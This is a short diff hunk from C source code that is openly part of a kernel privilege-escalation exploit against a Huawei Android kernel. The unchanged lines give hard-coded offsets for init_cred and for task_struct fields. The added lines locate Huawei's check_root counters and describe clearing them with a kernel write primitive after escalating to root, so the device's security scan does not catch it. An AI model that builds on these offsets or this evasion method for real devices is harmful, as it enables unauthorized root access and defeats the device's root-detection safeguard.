@@ -81,6 +81,14 @@
  * has real_cred/cred = init_cred (0x34a46a0) and comm = "swapper". */
 #define INIT_CRED_OFF 0x034a46a0ULL
 #define INIT_CRED (KIMAGE_TEXT_BASE + INIT_CRED_OFF)
+/* Huawei kernel check_root counters (security/check_root/check_root.c):
+ *   static struct checkroot_ref_cnt checkroot_ref;  (4 x u32 = 16 bytes)
+ * get_setids_state() at image offset 0x90f764 does adrp 0x3e16000 + add
+ * #0xfc4, so checkroot_ref sits at static VA 0xffffffc013e16fc4.  The
+ * exploit's HKIP setresgid/setresuid(0) increments these counters; HBN
+ * parity clears them (via the configfs kernel write primitive + readback)
+ * right after escalation and before the first hisecd SETIDS scan. */
+#define CHECKROOT_REF_OFF 0x03e16fc4ULL
 /* Real task_struct offsets derived directly from boot_unpack/kernel_Image disassembly
  * of copy_process() [0xffffffc0100bec9c]:
  * tasks @ 0x538, pid @ 0x640, tgid @ 0x644, real_cred @ 0x7f8, cred @ 0x800, comm @ 0x810. */
